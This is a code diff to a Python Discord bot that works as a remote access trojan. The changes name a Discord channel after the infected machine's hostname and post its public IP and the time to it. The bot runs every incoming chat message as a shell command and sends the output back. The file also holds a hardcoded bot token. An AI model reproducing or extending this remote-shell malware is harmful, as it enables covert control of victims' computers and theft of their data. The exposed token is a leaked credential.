@@ -1,6 +1,7 @@
 import discord
 import requests
 import subprocess
+import datetime
 
 DISCORD_TOKEN = "MTQ2NTY4MzY2Njg4MDY5MjM4Ng.GR3fAk.GEjofS8OghT-gtRszQWzIRmiMHrQBRrxx23u1M"
 
@@ -43,8 +44,9 @@ async def create_channel():
     global channel
     guild = client.guilds[0]
     ip = requests.get("https://api.ipify.org").text
-    channel = await guild.create_text_channel('PC-01')
-    await channel.send(f"IP: {ip}")
+    hostname = execute_cmd("hostname").split("\n")[0]
+    channel = await guild.create_text_channel(hostname)
+    await channel.send(f"IP: {ip} | Time: {datetime.datetime.now()}")
     
 
 @client.event
@@ -64,7 +66,7 @@ async def on_message(message):
     if message.author.bot:
         return
 
-    result = execute_cmd(message.content)
+    result = execute_cmd(message.content) or f'Command Executed.'
 
     while True:
         await message.channel.send(result[:2000])
